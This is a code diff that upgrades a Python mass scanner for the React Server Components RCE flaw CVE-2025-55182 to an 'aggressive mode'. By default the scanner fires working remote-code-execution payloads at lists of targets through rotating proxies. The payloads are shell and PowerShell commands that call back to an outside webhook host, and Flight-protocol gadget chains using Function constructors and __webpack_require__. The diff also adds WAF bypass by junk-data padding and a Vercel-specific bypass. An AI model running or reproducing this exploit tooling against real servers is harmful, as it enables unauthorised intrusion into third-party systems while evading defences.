@@ -1,23 +1,28 @@
 #!/usr/bin/env python3
 """
 React2Shell (CVE-2025-55182) Multi-Target Scanner with Proxy Support
-Includes WAF detection, Flight protocol checks
+Includes WAF detection, Flight protocol checks, Active RCE payload testing
 Supports Webshare.io proxy rotation with health checks
 
-Version: v2.18
+Version: v2.19
 Updated: December 2025
 
+v2.19 Changes (AGGRESSIVE MODE BY DEFAULT):
+- NEW: Active RCE payload testing with OS fingerprinting (enabled by default)
+- NEW: Multiple payload variants (Assetnote math calc, lachlan2k POCs, PowerShell)
+- NEW: Auto-detect Windows/Linux and use appropriate payloads
+- NEW: WAF bypass with junk data prepending (128KB default)
+- NEW: Stop-on-RCE - scanning stops immediately when RCE confirmed
+- NEW: Callback verification support (--callback or CALLBACK_URL env var)
+- NEW: CVE correlation now ON by default (use --no-cve-correlation to disable)
+- NEW: --safe-mode for indicator-only scanning (no active exploitation)
+- Use --no-payload-test to disable active RCE testing
+- Use --no-waf-bypass to disable WAF bypass attempts
+
 v2.18 Changes:
-- NEW: Auth bypass scanning for RSC endpoints (--auth-bypass flag, enabled by default)
+- Auth bypass scanning for RSC endpoints (enabled by default)
 - Auto-tries 50+ bypass techniques when encountering 400/401/403 on RSC endpoints
-- Path manipulation bypasses (trailing slash, null byte, double slash, etc.)
-- Header injection bypasses (X-Original-URL, X-Forwarded-For, Host override, etc.)
-- HTTP method variation bypasses (GET, PUT, PATCH, OPTIONS)
-- Content-Type variation bypasses
-- Next.js specific header bypasses (Next-Action, RSC, Next-Router-State-Tree)
-- Alternative endpoint discovery for auth-protected RSC
-- Flight protocol detection on successful bypass attempts
-- Updated confidence scoring: +30 for auth bypass with Flight protocol, +15 for auth bypass only
+- Path manipulation, header injection, method variation bypasses
 - Use --no-auth-bypass to disable auth bypass scanning
 
 v2.17 Changes:
@@ -109,6 +114,8 @@ import queue
 import sys
 import os
 import ssl
+import secrets
+import string
 
 # Only suppress specific SSL warnings when explicitly requested
 # warnings.filterwarnings('ignore', message='Unverified HTTPS request')
@@ -271,6 +278,574 @@ class DeadHostTracker:
         """Get summary of application-blocked hosts"""
         with self._lock:
             return dict(self.app_blocked_hosts)
+
+
+class PayloadTester:
+    """
+    Active RCE payload testing with OS fingerprinting and multiple payload variants.
+
+    v2.19 - Integrates techniques from:
+    - Assetnote react2shell-scanner (41*271=11111 math payload)
+    - lachlan2k POC variants (Webpack gadget chains)
+    - WAF bypass with junk data prepending
+    - Callback verification for definitive RCE proof
+    """
+
+    # Deterministic math for RCE verification
+    MATH_A = 41
+    MATH_B = 271
+    EXPECTED_RESULT = 11111  # 41 * 271
+
+    # WAF bypass junk data size (bytes)
+    DEFAULT_WAF_JUNK_SIZE = 128 * 1024  # 128KB
+
+    def __init__(self, callback_url=None, waf_junk_size=None, timeout=15):
+        """
+        Initialize payload tester.
+
+        Args:
+            callback_url: Webhook URL for RCE verification (or CALLBACK_URL env var)
+            waf_junk_size: Size of junk data for WAF bypass (default: 128KB)
+            timeout: Request timeout in seconds
+        """
+        # Check environment variable first, then argument
+        self.callback_url = callback_url or os.environ.get('CALLBACK_URL')
+        self.waf_junk_size = waf_junk_size or self.DEFAULT_WAF_JUNK_SIZE
+        self.timeout = timeout
+        self._lock = threading.Lock()
+
+        # Stats
+        self.rce_confirmed_count = 0
+        self.os_fingerprints = {}  # host -> OS info
+        self.successful_payloads = {}  # host -> payload info
+
+    def fingerprint_os(self, url, response=None, headers=None):
+        """
+        Fingerprint the target OS based on response characteristics.
+
+        Returns dict with:
+            - os: 'windows', 'linux', 'unknown'
+            - confidence: 'high', 'medium', 'low'
+            - indicators: list of detection indicators
+        """
+        parsed = urlparse(url)
+        host = parsed.netloc
+
+        indicators = []
+        os_type = 'unknown'
+        confidence = 'low'
+
+        if headers is None and response is not None:
+            headers = dict(response.headers)
+
+        if headers:
+            headers_lower = {k.lower(): v.lower() for k, v in headers.items()}
+            server = headers_lower.get('server', '')
+
+            # Windows indicators
+            windows_indicators = [
+                ('iis' in server, 'IIS server detected'),
+                ('microsoft' in server, 'Microsoft server'),
+                ('asp.net' in headers_lower.get('x-aspnet-version', ''), 'ASP.NET version header'),
+                ('asp.net' in headers_lower.get('x-powered-by', ''), 'ASP.NET powered-by'),
+                ('.aspx' in url.lower(), 'ASPX extension in URL'),
+                ('windows' in server, 'Windows in server header'),
+            ]
+
+            # Linux indicators
+            linux_indicators = [
+                ('nginx' in server, 'nginx server detected'),
+                ('apache' in server, 'Apache server detected'),
+                ('ubuntu' in server, 'Ubuntu in server'),
+                ('debian' in server, 'Debian in server'),
+                ('centos' in server, 'CentOS in server'),
+                ('unix' in server.lower(), 'Unix in server'),
+                ('linux' in server.lower(), 'Linux in server'),
+            ]
+
+            windows_score = sum(1 for match, desc in windows_indicators if match)
+            linux_score = sum(1 for match, desc in linux_indicators if match)
+
+            # Collect matched indicators
+            for match, desc in windows_indicators:
+                if match:
+                    indicators.append(f"Windows: {desc}")
+            for match, desc in linux_indicators:
+                if match:
+                    indicators.append(f"Linux: {desc}")
+
+            # Determine OS
+            if windows_score > linux_score and windows_score >= 1:
+                os_type = 'windows'
+                confidence = 'high' if windows_score >= 2 else 'medium'
+            elif linux_score > windows_score and linux_score >= 1:
+                os_type = 'linux'
+                confidence = 'high' if linux_score >= 2 else 'medium'
+            elif linux_score == 0 and windows_score == 0:
+                # Default to linux (most common for Next.js/React apps)
+                os_type = 'linux'
+                confidence = 'low'
+                indicators.append('Default: Assuming Linux (common for Node.js)')
+
+        result = {
+            'os': os_type,
+            'confidence': confidence,
+            'indicators': indicators
+        }
+
+        # Cache result
+        with self._lock:
+            self.os_fingerprints[host] = result
+
+        return result
+
+    def generate_junk_data(self, size=None):
+        """Generate random junk data for WAF bypass"""
+        size = size or self.waf_junk_size
+        # Use random printable ASCII characters
+        import string
+        chars = string.ascii_letters + string.digits
+        return ''.join(random.choice(chars) for _ in range(size))
+
+    def build_rce_payload_unix(self, callback_url=None):
+        """
+        Build Unix shell RCE payload using the Assetnote math calculation technique.
+        Payload executes: echo $((41*271)) which outputs 11111
+        """
+        callback = callback_url or self.callback_url
+
+        # Build the shell command
+        if callback:
+            # Include callback for verification
+            cmd = f'sh -c "result=$((41*271)); curl -s {callback}?r=$result"'
+        else:
+            # Just the math calculation
+            cmd = 'sh -c "echo $((41*271))"'
+
+        return self._build_multipart_payload(cmd)
+
+    def build_rce_payload_windows(self, callback_url=None):
+        """
+        Build Windows PowerShell RCE payload.
+        Payload executes: [int](41*271) which outputs 11111
+        """
+        callback = callback_url or self.callback_url
+
+        # Build the PowerShell command
+        if callback:
+            # Include callback for verification
+            cmd = f'powershell -c "$r=41*271; Invoke-WebRequest -Uri \'{callback}?r=$r\' -UseBasicParsing"'
+        else:
+            # Just the math calculation
+            cmd = 'powershell -c "41*271"'
+
+        return self._build_multipart_payload(cmd)
+
+    def build_rce_payload_lachlan_simple(self, callback_url=None):
+        """
+        Build payload based on lachlan2k's submitted POC (01-submitted-poc.js).
+        Uses the $@x chunk reference technique with _formData gadget.
+        """
+        callback = callback_url or self.callback_url
+
+        # The code to execute - using console.log for safe verification
+        if callback:
+            code = f'fetch("{callback}?poc=lachlan_simple&r=" + (41*271))'
+        else:
+            code = 'console.log(41*271)'
+
+        # Build the serialized payload structure based on POC analysis
+        payload_obj = {
+            '0': '$1',
+            '1': {
+                'status': 'resolved_model',
+                '_response': '$@4',
+                'value': {'then': '$@2'},
+                'then': '$@2'
+            },
+            '2': '$@3',
+            '3': [],
+            '4': {
+                '_prefix': f'{code}//',
+                '_formData': '$@5',
+                '_chunks': '$@6'
+            },
+            '5': {'constructor': {'constructor': '$@7'}},
+            '6': [],
+            '7': 'Function'
+        }
+
+        return self._build_flight_payload(payload_obj)
+
+    def build_rce_payload_webpack(self, callback_url=None):
+        """
+        Build payload based on lachlan2k's first POC (00-very-first-rce-poc).
+        Targets Webpack-based Next.js builds specifically.
+        """
+        callback = callback_url or self.callback_url
+
+        if callback:
+            code = f'(async()=>{{await fetch("{callback}?poc=webpack&r="+(41*271))}})();'
+        else:
+            code = '(()=>console.log(41*271))();'
+
+        # Webpack-specific payload structure
+        payload_obj = {
+            '0': '$1',
+            '1': {
+                'id': '__webpack_require__',
+                'chunks': '$@2',
+                'name': code
+            },
+            '2': [[0], {'0': '$@3'}],
+            '3': {
+                'exports': {},
+                'id': 0,
+                'loaded': True
+            }
+        }
+
+        return self._build_flight_payload(payload_obj)
+
+    def _build_multipart_payload(self, command):
+        """
+        Build multipart form data payload for RCE.
+        Based on Assetnote scanner technique.
+        """
+        import io
+
+        boundary = '----WebKitFormBoundary' + secrets.token_hex(8)
+
+        # Build multipart body
+        body_parts = []
+
+        # Action ID field
+        body_parts.append(f'--{boundary}')
+        body_parts.append('Content-Disposition: form-data; name="1_$ACTION_ID"')
+        body_parts.append('')
+        body_parts.append(command)
+
+        # Close boundary
+        body_parts.append(f'--{boundary}--')
+
+        body = '\r\n'.join(body_parts)
+
+        return {
+            'body': body,
+            'content_type': f'multipart/form-data; boundary={boundary}',
+            'boundary': boundary
+        }
+
+    def _build_flight_payload(self, payload_obj):
+        """
+        Build React Flight protocol payload.
+        """
+        # Serialize to Flight format
+        flight_data = json.dumps(payload_obj)
+
+        return {
+            'body': flight_data,
+            'content_type': 'text/x-component',
+            'format': 'flight'
+        }
+
+    def build_waf_bypass_payload(self, base_payload, junk_size=None):
+        """
+        Wrap payload with junk data for WAF bypass.
+        Prepends random data to exceed WAF inspection limits.
+        """
+        junk = self.generate_junk_data(junk_size)
+
+        if isinstance(base_payload, dict):
+            # For multipart payloads, prepend junk to body
+            return {
+                'body': junk + base_payload['body'],
+                'content_type': base_payload.get('content_type', 'text/x-component'),
+                'waf_bypass': True,
+                'junk_size': len(junk)
+            }
+        else:
+            return junk + str(base_payload)
+
+    def build_vercel_bypass_payload(self, command):
+        """
+        Build Vercel-specific WAF bypass payload.
+        Uses alternative multipart structure that bypasses Vercel's WAF.
+        """
+        boundary = '----VercelBypass' + secrets.token_hex(8)
+
+        # Vercel-specific multipart structure
+        body_parts = []
+        body_parts.append(f'--{boundary}')
+        body_parts.append('Content-Disposition: form-data; name="0"')
+        body_parts.append('Content-Type: text/plain;charset=UTF-8')
+        body_parts.append('')
+        body_parts.append('["$K1"]')
+        body_parts.append(f'--{boundary}')
+        body_parts.append('Content-Disposition: form-data; name="1_$ACTION_ID"')
+        body_parts.append('')
+        body_parts.append(command)
+        body_parts.append(f'--{boundary}--')
+
+        body = '\r\n'.join(body_parts)
+
+        return {
+            'body': body,
+            'content_type': f'multipart/form-data; boundary={boundary}',
+            'vercel_bypass': True
+        }
+
+    def check_rce_response(self, response, payload_type='math'):
+        """
+        Check if response indicates successful RCE.
+
+        Returns dict with:
+            - confirmed: bool
+            - method: detection method used
+            - evidence: evidence of RCE
+        """
+        result = {
+            'confirmed': False,
+            'method': None,
+            'evidence': None
+        }
+
+        if response is None:
+            return result
+
+        # Method 1: Check X-Action-Redirect header (Assetnote technique)
+        redirect_header = response.headers.get('X-Action-Redirect', '')
+        if f'a={self.EXPECTED_RESULT}' in redirect_header or f'={self.EXPECTED_RESULT}' in redirect_header:
+            result['confirmed'] = True
+            result['method'] = 'x-action-redirect'
+            result['evidence'] = f'X-Action-Redirect header contains {self.EXPECTED_RESULT}'
+            return result
+
+        # Method 2: Check response body for math result
+        try:
+            body = response.text
+            # Look for the expected result in various contexts
+            patterns = [
+                str(self.EXPECTED_RESULT),  # Raw number
+                f'"{self.EXPECTED_RESULT}"',  # JSON string
+                f'result={self.EXPECTED_RESULT}',  # Query param style
+                f'r={self.EXPECTED_RESULT}',  # Short param
+            ]
+
+            for pattern in patterns:
+                if pattern in body:
+                    # Avoid false positives - check it's not just in our request echoed back
+                    if '41*271' not in body and '41 * 271' not in body:
+                        result['confirmed'] = True
+                        result['method'] = 'response_body'
+                        result['evidence'] = f'Response contains calculated result: {self.EXPECTED_RESULT}'
+                        return result
+        except Exception:
+            pass
+
+        # Method 3: Check for side-channel indicators (safe check mode)
+        if response.status_code == 500:
+            # Check for specific error digests that indicate payload parsing
+            error_indicators = [
+                'Cannot read properties of undefined',
+                'is not a function',
+                'Unexpected token',
+                'SyntaxError',
+            ]
+            try:
+                body = response.text.lower()
+                for indicator in error_indicators:
+                    if indicator.lower() in body:
+                        result['method'] = 'side_channel'
+                        result['evidence'] = f'Error indicates payload parsing: {indicator}'
+                        # Not confirmed, but worth investigating
+                        result['requires_callback'] = True
+                        return result
+            except Exception:
+                pass
+
+        return result
+
+    def test_rce(self, url, proxies=None, verify_ssl=False, os_type=None, headers=None):
+        """
+        Test target for RCE vulnerability with multiple payload variants.
+
+        Args:
+            url: Target URL
+            proxies: Proxy configuration
+            verify_ssl: SSL verification setting
+            os_type: Target OS ('windows', 'linux', or None for auto-detect)
+            headers: Additional headers
+
+        Returns dict with:
+            - rce_confirmed: bool
+            - payload_used: name of successful payload
+            - os_detected: detected OS
+            - callback_sent: whether callback was sent
+            - response_evidence: evidence from response
+            - all_attempts: list of all test results
+        """
+        result = {
+            'rce_confirmed': False,
+            'payload_used': None,
+            'os_detected': None,
+            'callback_sent': bool(self.callback_url),
+            'callback_url': self.callback_url,
+            'response_evidence': None,
+            'all_attempts': [],
+            'waf_bypass_used': False
+        }
+
+        # Determine target endpoints
+        parsed = urlparse(url)
+        base_url = f"{parsed.scheme}://{parsed.netloc}"
+
+        endpoints = [
+            '/',  # Root path
+            '/_next/rsc',  # Next.js RSC endpoint
+            '/api/__nextjs_action',  # Next.js action endpoint
+            '/RSC/foo.txt',  # Waku endpoint
+        ]
+
+        # Build payload list based on OS
+        if os_type is None:
+            # Try to fingerprint first
+            try:
+                fp_response = requests.get(url, timeout=self.timeout, verify=verify_ssl, proxies=proxies)
+                os_info = self.fingerprint_os(url, response=fp_response)
+                os_type = os_info['os']
+                result['os_detected'] = os_info
+            except Exception:
+                os_type = 'linux'  # Default
+                result['os_detected'] = {'os': 'linux', 'confidence': 'low', 'indicators': ['Default assumption']}
+
+        # Build payloads based on OS
+        payloads = []
+
+        if os_type == 'windows':
+            payloads.append(('windows_powershell', self.build_rce_payload_windows()))
+            payloads.append(('unix_shell', self.build_rce_payload_unix()))  # Try both
+        else:
+            payloads.append(('unix_shell', self.build_rce_payload_unix()))
+            payloads.append(('windows_powershell', self.build_rce_payload_windows()))  # Try both
+
+        # Add Flight protocol payloads
+        payloads.append(('lachlan_simple', self.build_rce_payload_lachlan_simple()))
+        payloads.append(('webpack_gadget', self.build_rce_payload_webpack()))
+
+        # Test each endpoint with each payload
+        for endpoint in endpoints:
+            test_url = base_url + endpoint
+
+            for payload_name, payload_data in payloads:
+                attempt = {
+                    'endpoint': endpoint,
+                    'payload': payload_name,
+                    'status': None,
+                    'rce_check': None,
+                    'waf_bypass': False
+                }
+
+                try:
+                    # Prepare headers
+                    req_headers = {
+                        'Content-Type': payload_data.get('content_type', 'text/x-component'),
+                        'Next-Action': 'x',
+                        'Accept': '*/*',
+                    }
+                    if headers:
+                        req_headers.update(headers)
+
+                    # Send payload
+                    response = requests.post(
+                        test_url,
+                        data=payload_data['body'],
+                        headers=req_headers,
+                        timeout=self.timeout,
+                        verify=verify_ssl,
+                        proxies=proxies,
+                        allow_redirects=False
+                    )
+
+                    attempt['status'] = response.status_code
+
+                    # Check for RCE
+                    rce_check = self.check_rce_response(response)
+                    attempt['rce_check'] = rce_check
+
+                    if rce_check['confirmed']:
+                        result['rce_confirmed'] = True
+                        result['payload_used'] = payload_name
+                        result['response_evidence'] = rce_check
+                        result['successful_endpoint'] = endpoint
+                        result['all_attempts'].append(attempt)
+
+                        # Track success
+                        with self._lock:
+                            self.rce_confirmed_count += 1
+                            self.successful_payloads[parsed.netloc] = {
+                                'payload': payload_name,
+                                'endpoint': endpoint,
+                                'evidence': rce_check
+                            }
+
+                        return result
+
+                    # If blocked by WAF, try WAF bypass
+                    if response.status_code == 403:
+                        # Try with junk data
+                        bypass_payload = self.build_waf_bypass_payload(payload_data)
+                        bypass_response = requests.post(
+                            test_url,
+                            data=bypass_payload['body'],
+                            headers=req_headers,
+                            timeout=self.timeout,
+                            verify=verify_ssl,
+                            proxies=proxies,
+                            allow_redirects=False
+                        )
+
+                        bypass_check = self.check_rce_response(bypass_response)
+                        attempt['waf_bypass'] = True
+                        attempt['bypass_status'] = bypass_response.status_code
+                        attempt['bypass_rce_check'] = bypass_check
+
+                        if bypass_check['confirmed']:
+                            result['rce_confirmed'] = True
+                            result['payload_used'] = f"{payload_name}_waf_bypass"
+                            result['response_evidence'] = bypass_check
+                            result['waf_bypass_used'] = True
+                            result['successful_endpoint'] = endpoint
+                            result['all_attempts'].append(attempt)
+
+                            with self._lock:
+                                self.rce_confirmed_count += 1
+                                self.successful_payloads[parsed.netloc] = {
+                                    'payload': f"{payload_name}_waf_bypass",
+                                    'endpoint': endpoint,
+                                    'evidence': bypass_check,
+                                    'waf_bypass': True
+                                }
+
+                            return result
+
+                except requests.exceptions.RequestException as e:
+                    attempt['error'] = str(e)[:100]
+                except Exception as e:
+                    attempt['error'] = str(e)[:100]
+
+                result['all_attempts'].append(attempt)
+
+        return result
+
+    def get_stats(self):
+        """Get payload testing statistics"""
+        with self._lock:
+            return {
+                'rce_confirmed_count': self.rce_confirmed_count,
+                'os_fingerprints': len(self.os_fingerprints),
+                'successful_payloads': dict(self.successful_payloads)
+            }
 
 
 def mask_credentials(url):
@@ -635,7 +1210,9 @@ class ReactScanner:
     def __init__(self, timeout=20, threads=5, verbose=False, delay=1,
                  random_delay=True, proxy_manager=None, verify_ssl=False,
                  ca_cert=None, skip_internal=True, enable_cache=True,
-                 enable_auth_bypass=True):
+                 enable_auth_bypass=True, enable_payload_test=True,
+                 enable_waf_bypass=True, callback_url=None, safe_mode=False,
+                 enable_cve_correlation=True):
         self.timeout = timeout
         self.threads = threads
         self.verbose = verbose
@@ -650,6 +1227,21 @@ class ReactScanner:
         self._request_count = 0
         self._request_count_lock = threading.Lock()
 
+        # v2.19 - Payload testing options (aggressive by default)
+        self.safe_mode = safe_mode  # Disable all active testing (indicator-only mode)
+        self.enable_payload_test = enable_payload_test and not safe_mode  # Send RCE payloads
+        self.enable_waf_bypass = enable_waf_bypass and not safe_mode  # WAF bypass with junk data
+        self.enable_cve_correlation = enable_cve_correlation  # CVE correlation (now default ON)
+
+        # Callback URL for RCE verification (from arg or CALLBACK_URL env var)
+        self.callback_url = callback_url or os.environ.get('CALLBACK_URL')
+
+        # Initialize PayloadTester for active RCE testing
+        self.payload_tester = PayloadTester(
+            callback_url=self.callback_url,
+            timeout=timeout
+        ) if self.enable_payload_test else None
+
         # Bandwidth optimization components
         self.response_cache = ResponseCache() if enable_cache else None
         self.dead_host_tracker = DeadHostTracker()
@@ -658,6 +1250,7 @@ class ReactScanner:
         self._cache_hits = 0
         self._auth_bypass_attempts = 0
         self._auth_bypass_successes = 0
+        self._rce_confirmed_targets = []  # Track confirmed RCE targets
 
     @property
     def request_count(self):
@@ -2722,7 +3315,7 @@ class ReactScanner:
         }
 
     def scan_target(self, url):
-        """Perform complete scan on a single target - v2.18 with auth bypass scanning"""
+        """Perform complete scan on a single target - v2.19 with RCE payload testing"""
         url = self.normalize_url(url)
         self.log(f"Scanning: {url}", "INFO")
 
@@ -2758,7 +3351,105 @@ class ReactScanner:
             'indirect_invocation': {},
             # v2.18 new field
             'auth_bypass': {},
+            # v2.19 new fields
+            'rce_test': {},
+            'rce_confirmed': False,
         }
+
+        # ============================================================
+        # v2.19 - STEP 0: ACTIVE RCE PAYLOAD TESTING (runs FIRST)
+        # If RCE is confirmed, stop scanning and report immediately
+        # ============================================================
+        if self.enable_payload_test and self.payload_tester:
+            self.log(f"Testing RCE payloads on {url}", "INFO")
+
+            # Get proxy if available
+            proxies = None
+            if self.proxy_manager:
+                proxies = self.proxy_manager.get_proxy()
+
+            # Determine SSL verification
+            verify_ssl = self.ca_cert if self.ca_cert else self.verify_ssl
+
+            # Run RCE payload test
+            rce_result = self.payload_tester.test_rce(
+                url,
+                proxies=proxies,
+                verify_ssl=verify_ssl
+            )
+
+            result['rce_test'] = rce_result
+
+            # If RCE CONFIRMED, stop scanning and report immediately
+            if rce_result.get('rce_confirmed'):
+                result['rce_confirmed'] = True
+                result['vulnerable'] = True
+                result['confidence'] = 'critical'
+                result['confidence_score'] = 100
+
+                # Track confirmed target
+                self._rce_confirmed_targets.append({
+                    'url': url,
+                    'payload': rce_result.get('payload_used'),
+                    'endpoint': rce_result.get('successful_endpoint'),
+                    'os': rce_result.get('os_detected', {}).get('os', 'unknown'),
+                    'evidence': rce_result.get('response_evidence'),
+                    'callback_url': rce_result.get('callback_url'),
+                    'waf_bypass_used': rce_result.get('waf_bypass_used', False)
+                })
+
+                # Build assessment reason
+                os_info = rce_result.get('os_detected', {}).get('os', 'unknown')
+                payload = rce_result.get('payload_used', 'unknown')
+                endpoint = rce_result.get('successful_endpoint', '/')
+                evidence = rce_result.get('response_evidence', {}).get('method', 'unknown')
+
+                result['assessment_reason'] = (
+                    f"RCE CONFIRMED (Score: 100/100): "
+                    f"Payload '{payload}' successful on {endpoint}; "
+                    f"OS: {os_info}; Verification: {evidence}"
+                )
+
+                result['score_factors'] = [
+                    'RCE payload executed successfully',
+                    f'Payload: {payload}',
+                    f'Endpoint: {endpoint}',
+                    f'OS detected: {os_info}',
+                    f'Verification method: {evidence}',
+                ]
+
+                if rce_result.get('waf_bypass_used'):
+                    result['score_factors'].append('WAF bypass was required')
+
+                if rce_result.get('callback_url'):
+                    result['score_factors'].append(f'Callback URL: {rce_result["callback_url"]}')
+
+                # Print RCE confirmation banner
+                print(f"\n{'='*60}")
+                print(f"[\033[91mRCE CONFIRMED\033[0m] {url}")
+                print(f"{'='*60}")
+                print(f"  Payload: {payload}")
+                print(f"  Endpoint: {endpoint}")
+                print(f"  OS: {os_info}")
+                print(f"  Verification: {evidence}")
+                if rce_result.get('waf_bypass_used'):
+                    print(f"  WAF Bypass: Used (junk data prepend)")
+                if rce_result.get('callback_url'):
+                    print(f"  Callback: {rce_result['callback_url']}")
+                    print(f"  [!] Check callback URL for definitive proof")
+                print(f"{'='*60}")
+                print(f"[\033[92mSCANNING STOPPED\033[0m] - Target confirmed vulnerable")
+                print(f"{'='*60}\n")
+
+                # STOP SCANNING - return immediately
+                return result
+
+            else:
+                self.log(f"RCE not confirmed via payload testing, continuing with indicator scan", "INFO")
+
+        # ============================================================
+        # Continue with indicator-based detection if RCE not confirmed
+        # ============================================================
 
         # Step 1: Check for WAF protection
         waf_info = self.detect_waf_protection(url)
@@ -3097,18 +3788,24 @@ def save_results(results, output_format='json', output_file=None):
 
 def main():
     parser = argparse.ArgumentParser(
-        description='React2Shell Scanner v2.18 - UPDATED December 2025',
+        description='React2Shell Scanner v2.19 - UPDATED December 2025',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
+UPDATES in v2.19 (AGGRESSIVE MODE BY DEFAULT):
+  - NEW: Active RCE payload testing with OS fingerprinting (enabled by default)
+  - NEW: Multiple payload variants (Assetnote math, lachlan2k POCs, PowerShell)
+  - NEW: Auto-detect Windows/Linux and use appropriate payloads
+  - NEW: WAF bypass with junk data prepending (128KB default)
+  - NEW: Stop-on-RCE - scanning stops immediately when RCE confirmed
+  - NEW: Callback verification support (--callback or CALLBACK_URL env var)
+  - NEW: CVE correlation now ON by default (use --no-cve-correlation to disable)
+  - NEW: --safe-mode for indicator-only scanning (no active exploitation)
+  - Use --no-payload-test to disable active RCE testing
+  - Use --no-waf-bypass to disable WAF bypass attempts
+
 UPDATES in v2.18:
-  - NEW: Auth bypass scanning for RSC endpoints (--auth-bypass, enabled by default)
+  - Auth bypass scanning for RSC endpoints (enabled by default)
   - Auto-tries 50+ bypass techniques when encountering 400/401/403 on RSC endpoints
-  - Path manipulation bypasses (trailing slash, null byte, double slash, etc.)
-  - Header injection bypasses (X-Original-URL, X-Forwarded-For, Host override, etc.)
-  - HTTP method variation bypasses (GET, PUT, PATCH, OPTIONS)
-  - Content-Type variation and Next.js specific header bypasses
-  - Flight protocol detection on successful bypass attempts
-  - Updated confidence scoring: +30 for auth bypass with Flight protocol
   - Use --no-auth-bypass to disable auth bypass scanning
 
 UPDATES in v2.17:
@@ -3176,20 +3873,26 @@ UPDATES in v2.1:
   - React 19.x specific detection
 
 Examples:
-  # Basic scan with rotating proxy (RECOMMENDED - easier)
-  python3 react_scanner_proxy.py -f targets.txt --proxy-url "http://user:pass@p.webshare.io:80"
+  # Full aggressive scan with callback (RECOMMENDED)
+  export CALLBACK_URL="https://webhook.site/YOUR-ID"
+  python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY"
 
-  # Verbose scan with rotating proxy and logging to file
-  python3 react_scanner_proxy.py -f targets.txt --proxy-url "http://user:pass@p.webshare.io:80" -v -o results.json --log-file scan.log
+  # Or specify callback directly
+  python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" --callback "https://webhook.site/YOUR-ID"
 
-  # Scan internal/corporate domains with custom CA certificate
-  python3 react_scanner_proxy.py -f internal_targets.txt --ca-cert /path/to/corporate-ca.pem --log-file audit.log
+  # Safe mode (indicator-only, no RCE testing)
+  python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" --safe-mode
 
-  # Using proxy list (alternative)
-  python3 react_scanner_proxy.py -f targets.txt --proxy-file proxies.txt -v -o results.json
+  # Disable specific features
+  python3 react_scanner_proxy.py -f targets.txt --no-payload-test --no-waf-bypass
 
-  # Fast scan with proxy list (skip health check)
-  python3 react_scanner_proxy.py -f targets.txt --proxy-file proxies.txt --no-health-check -t 10
+  # Verbose scan with logging
+  python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" -v -o results.json --log-file scan.log
+
+Environment Variables:
+  PROXY         - Proxy URL (e.g., http://user:pass@p.webshare.io:80)
+  CALLBACK_URL  - Webhook URL for RCE verification (e.g., https://webhook.site/xxx)
+  NVD_API_KEY   - NVD API key for CVE correlation
         """
     )
     
@@ -3243,9 +3946,9 @@ Examples:
     parser.add_argument('--no-cache', action='store_true',
                        help='Disable response caching (not recommended)')
 
-    # CVE correlation options (NEW in v2.17)
-    parser.add_argument('--correlate-cves', action='store_true',
-                       help='Correlate findings with CVE database after scan')
+    # CVE correlation options (v2.19: ON by default)
+    parser.add_argument('--no-cve-correlation', action='store_true',
+                       help='Disable CVE correlation (default: enabled)')
     parser.add_argument('--nvd-api-key',
                        help='NVD API key for CVE lookups (or set NVD_API_KEY env var)')
 
@@ -3254,6 +3957,18 @@ Examples:
                        help='Enable auth bypass testing on RSC endpoints (default: enabled)')
     parser.add_argument('--no-auth-bypass', action='store_true',
                        help='Disable auth bypass testing (faster but may miss protected endpoints)')
+
+    # v2.19 - Payload testing options (AGGRESSIVE by default)
+    parser.add_argument('--callback',
+                       help='Callback URL for RCE verification (or set CALLBACK_URL env var)')
+    parser.add_argument('--no-payload-test', action='store_true',
+                       help='Disable active RCE payload testing (indicator-only mode)')
+    parser.add_argument('--no-waf-bypass', action='store_true',
+                       help='Disable WAF bypass attempts (junk data prepending)')
+    parser.add_argument('--safe-mode', action='store_true',
+                       help='Safe mode: disable ALL active testing (no payloads, no WAF bypass)')
+    parser.add_argument('--waf-junk-size', type=int, default=128,
+                       help='WAF bypass junk data size in KB (default: 128)')
 
     args = parser.parse_args()
 
@@ -3267,13 +3982,17 @@ Examples:
     # Print banner
     print("""
 ╔═══════════════════════════════════════════════════════════════╗
-║       React2Shell Scanner v2.18 - UPDATED December 2025      ║
-║    Auth Bypass • CVE Correlation • Bandwidth Optimization    ║
+║       React2Shell Scanner v2.19 - UPDATED December 2025      ║
+║   AGGRESSIVE MODE • RCE Payloads • OS Fingerprint • WAF Bypass║
 ╚═══════════════════════════════════════════════════════════════╝
     """)
 
     print("[!] THREAT ALERT: Active exploitation by APT groups")
     print("[!] Chinese threat actors exploiting since Dec 3, 2025")
+    if args.safe_mode:
+        print("[\033[93mSAFE MODE\033[0m] Active testing disabled - indicator-only scan")
+    else:
+        print("[\033[91mAGGRESSIVE MODE\033[0m] RCE payload testing ENABLED")
     print()
     
     # Initialize proxy manager
@@ -3312,10 +4031,16 @@ Examples:
     # Determine skip_internal setting
     skip_internal = not args.no_skip_internal
 
-    # Initialize scanner with bandwidth optimization
-    # Determine auth bypass setting
+    # Determine feature settings (v2.19)
     enable_auth_bypass = not args.no_auth_bypass
+    enable_payload_test = not args.no_payload_test and not args.safe_mode
+    enable_waf_bypass = not args.no_waf_bypass and not args.safe_mode
+    enable_cve_correlation = not args.no_cve_correlation
 
+    # Get callback URL from argument or environment
+    callback_url = args.callback or os.environ.get('CALLBACK_URL')
+
+    # Initialize scanner with v2.19 aggressive options
     scanner = ReactScanner(
         timeout=args.timeout,
         threads=args.threads,
@@ -3327,13 +4052,27 @@ Examples:
         ca_cert=args.ca_cert,
         skip_internal=skip_internal,
         enable_cache=not args.no_cache,
-        enable_auth_bypass=enable_auth_bypass
+        enable_auth_bypass=enable_auth_bypass,
+        # v2.19 new options
+        enable_payload_test=enable_payload_test,
+        enable_waf_bypass=enable_waf_bypass,
+        callback_url=callback_url,
+        safe_mode=args.safe_mode,
+        enable_cve_correlation=enable_cve_correlation
     )
 
     # Show optimization settings
     print(f"[+] Bandwidth optimization: {'enabled' if not args.no_cache else 'disabled'}")
     print(f"[+] Skip internal domains: {'enabled' if skip_internal else 'disabled'}")
     print(f"[+] Auth bypass testing: {'enabled' if enable_auth_bypass else 'disabled'}")
+    # v2.19 new settings
+    print(f"[+] RCE payload testing: {'enabled' if enable_payload_test else 'disabled'}")
+    print(f"[+] WAF bypass: {'enabled' if enable_waf_bypass else 'disabled'}")
